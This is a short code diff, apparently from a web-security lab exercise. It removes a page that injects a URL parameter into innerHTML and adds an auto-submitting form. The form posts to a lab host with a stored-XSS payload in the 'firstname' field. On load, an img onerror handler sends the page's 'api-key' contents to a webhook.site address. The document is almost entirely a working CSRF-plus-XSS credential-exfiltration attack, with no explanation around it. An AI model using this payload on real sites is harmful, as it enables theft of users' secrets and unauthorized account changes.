@@ -1,11 +1,13 @@
-<body><script>
-  const value = new URLSearchParams(window.location.search).get(
-    "html",
-  );
-  if (value) {
-
-    document.body.innerHTML = value
-  }
-  
-</script>
-</body>
+<form
+  method="POST"
+  action="https://b7dd91e8edeb.pwnbox-lab.com/profile"
+  id="form"
+>
+  <input
+    id="firstname"
+    name="firstname"
+    type="text"
+    value="test12<img src=x onerror=fetch(`https://webhook.site/aee62683-bc5d-446f-8c32-5a0c8ab6bab7?key=${window['api-key'].innerHTML}`) />"
+  />
+</form>
+<script>form.submit()</script>
